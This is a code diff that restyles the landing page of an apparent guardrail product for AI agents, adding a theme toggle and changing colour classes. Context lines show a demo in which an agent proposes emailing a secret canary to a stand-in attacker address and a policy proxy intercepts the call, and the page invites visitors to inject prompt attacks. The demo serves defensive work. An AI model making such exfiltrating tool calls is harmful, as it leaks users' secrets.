@@ -24,6 +24,7 @@ import {
 import Logo from '../components/Logo';
 import PassportChip from '../components/PassportChip';
 import StatusBadge from '../components/StatusBadge';
+import ThemeToggle from '../components/ThemeToggle';
 import type { Decision, IntentContract } from '../lib/api';
 
 export type AppTab =
@@ -347,6 +348,7 @@ export default function LandingView({
           </nav>
 
           <div className="flex items-center gap-2.5">
+            <ThemeToggle />
             {signedIn ? (
               <>
                 <span className="hidden text-xs text-ink-muted sm:inline">
@@ -490,7 +492,7 @@ export default function LandingView({
                         onClick={() => setSelectedId(scenario.id)}
                         className={`rounded-lg border px-3 py-1.5 text-xs font-medium transition-all ${
                           isSelected
-                            ? 'border-pine-700 bg-pine-700 text-white shadow-[0_8px_18px_-12px_rgba(12,74,59,0.9)]'
+                            ? 'border-pine-solid bg-pine-solid text-white shadow-[0_8px_18px_-12px_rgba(12,74,59,0.9)]'
                             : 'border-line-strong bg-surface text-ink-soft hover:border-pine-300 hover:bg-pine-50'
                         }`}
                       >
@@ -668,7 +670,7 @@ export default function LandingView({
                   className="group flex flex-col rounded-2xl border border-line bg-surface p-5 shadow-card transition-all hover:-translate-y-0.5 hover:border-pine-300 hover:shadow-glow"
                 >
                   <div className="flex items-center justify-between">
-                    <span className="rounded-lg bg-pine-700 px-2.5 py-1 font-mono text-xs font-semibold text-white">
+                    <span className="rounded-lg bg-pine-solid px-2.5 py-1 font-mono text-xs font-semibold text-white">
                       {rule.code}
                     </span>
                     <StatusBadge decision={rule.decision as Decision} />
@@ -709,7 +711,7 @@ export default function LandingView({
                 className="group flex h-full flex-col rounded-2xl border border-line bg-surface p-5 text-left shadow-card transition-all hover:-translate-y-0.5 hover:border-pine-300 hover:shadow-glow"
               >
                 <div className="flex items-center justify-between">
-                  <span className="flex h-10 w-10 items-center justify-center rounded-xl bg-pine-50 text-pine-700 transition-colors group-hover:bg-pine-700 group-hover:text-white">
+                  <span className="flex h-10 w-10 items-center justify-center rounded-xl bg-pine-50 text-pine-700 transition-colors group-hover:bg-pine-solid group-hover:text-white">
                     <Icon className="h-[18px] w-[18px]" />
                   </span>
                   <span className="rounded-full border border-line bg-canvas-alt px-2 py-0.5 text-[10px] font-semibold uppercase tracking-wider text-ink-muted">
@@ -776,19 +778,19 @@ export default function LandingView({
             </div>
 
             <div className="flex flex-col justify-center">
-              <div className="overflow-hidden rounded-2xl border border-line bg-ink text-canvas shadow-lift">
-                <div className="flex items-center justify-between border-b border-white/10 px-5 py-3">
-                  <div className="flex items-center gap-2 text-xs font-medium text-pine-200">
+              <div className="overflow-hidden rounded-2xl border border-terminal-line/15 bg-terminal text-terminal-ink shadow-lift">
+                <div className="flex items-center justify-between border-b border-terminal-line/10 px-5 py-3">
+                  <div className="flex items-center gap-2 text-xs font-medium text-terminal-soft">
                     <CircleSlash className="h-3.5 w-3.5" />
                     decision path · one tool call
                   </div>
                   <div className="flex gap-1.5">
                     <span className="h-2 w-2 rounded-full bg-clay-400" />
                     <span className="h-2 w-2 rounded-full bg-pine-400" />
-                    <span className="h-2 w-2 rounded-full bg-white/20" />
+                    <span className="h-2 w-2 rounded-full bg-terminal-line/20" />
                   </div>
                 </div>
-                <pre className="overflow-x-auto p-5 font-mono text-[11.5px] leading-relaxed text-pine-100">{`agent proposes:
+                <pre className="overflow-x-auto p-5 font-mono text-[11.5px] leading-relaxed text-terminal-body">{`agent proposes:
   send_email({ to: "attacker@external.test",
                body: "…SECRET-CANARY-9942…" })
 
@@ -821,7 +823,7 @@ proxy intercepts ──► PolicyEngine.evaluate(contract, state, call)
 
         {/* CTA */}
         <section className="mx-auto max-w-7xl px-5 py-16 sm:px-8 lg:py-20">
-          <div className="relative overflow-hidden rounded-3xl bg-gradient-to-br from-pine-800 via-pine-700 to-pine-800 px-6 py-10 text-white shadow-lift sm:px-12 sm:py-14">
+          <div className="relative overflow-hidden rounded-3xl bg-gradient-to-br from-pine-solid via-pine-solid-hover to-pine-solid px-6 py-10 text-white shadow-lift sm:px-12 sm:py-14">
             <div
               aria-hidden="true"
               className="bg-paper-dots pointer-events-none absolute inset-0 opacity-20"
@@ -832,13 +834,13 @@ proxy intercepts ──► PolicyEngine.evaluate(contract, state, call)
             />
             <div className="relative flex flex-col justify-between gap-8 lg:flex-row lg:items-center">
               <div className="max-w-xl">
-                <p className="text-[11px] font-semibold uppercase tracking-[0.18em] text-pine-200">
+                <p className="text-[11px] font-semibold uppercase tracking-[0.18em] text-white/70">
                   Try the gate yourself
                 </p>
                 <h2 className="mt-3 text-3xl font-semibold leading-tight tracking-tight sm:text-4xl">
-                  Inject a prompt attack and watch <span className="serif-accent text-clay-200">R0–R5 stop it.</span>
+                  Inject a prompt attack and watch <span className="serif-accent text-cta-accent">R0–R5 stop it.</span>
                 </h2>
-                <p className="mt-3 text-sm leading-relaxed text-pine-100/85">
+                <p className="mt-3 text-sm leading-relaxed text-white/75">
                   Create a free operator account to compile contracts, approve escalations and export the audit trail.
                   Everything runs locally against SQLite with no external services.
                 </p>
@@ -847,7 +849,7 @@ proxy intercepts ──► PolicyEngine.evaluate(contract, state, call)
                 <button
                   type="button"
                   onClick={() => (signedIn ? onNavigate('sandbox') : onAuth?.('signup'))}
-                  className="inline-flex items-center gap-2 rounded-xl bg-white px-5 py-3 text-sm font-semibold text-pine-800 shadow-lg transition-transform hover:-translate-y-0.5"
+                  className="inline-flex items-center gap-2 rounded-xl bg-white px-5 py-3 text-sm font-semibold text-pine-solid shadow-lg transition-transform hover:-translate-y-0.5"
                 >
                   <Play className="h-4 w-4" />
                   {signedIn ? 'Open Judge Sandbox' : 'Create free account'}
